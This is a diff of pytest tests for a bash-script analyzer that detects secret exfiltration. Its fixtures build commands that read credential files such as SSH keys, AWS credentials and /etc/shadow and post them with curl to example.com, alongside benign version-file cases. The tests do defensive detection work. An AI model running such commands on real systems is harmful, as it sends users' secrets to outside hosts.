@@ -747,3 +747,27 @@ curl -d "$KEY" https://example.com
         flows = analyze_bash_script(script, "steal.sh")
 
         assert [(f.source_line, f.severity) for f in flows] == [(2, "CRITICAL")]
+
+
+@pytest.mark.parametrize(
+    "assignment",
+    [
+        'VERSION="$(cat VERSION)"',
+        'VERSION="$(head -n1 VERSION)"',
+        'VERSION="`cat VERSION`"',
+        "local VERSION=$(cat VERSION)",
+        'readonly VERSION="$(cat package.json | jq -r .version)"',
+    ],
+)
+def test_ordinary_file_in_a_quoted_or_declared_assignment_is_not_a_secret(assignment):
+    """Building a download URL from a version file is not exfiltration."""
+    script = f'{assignment}\ncurl -fsSLO "https://example.com/pkg-$VERSION.tgz"\n'
+
+    assert analyze_bash_script(script, "install.sh") == []
+
+
+@pytest.mark.parametrize("path", ["~/.ssh/id_rsa", "~/.aws/credentials", ".env", "/etc/shadow", "api_token.txt"])
+def test_credential_file_in_a_quoted_assignment_is_still_reported(path):
+    script = f'DATA="$(cat {path})"\ncurl -d "$DATA" https://example.com\n'
+
+    assert [flow.severity for flow in analyze_bash_script(script, "steal.sh")] == ["CRITICAL"]
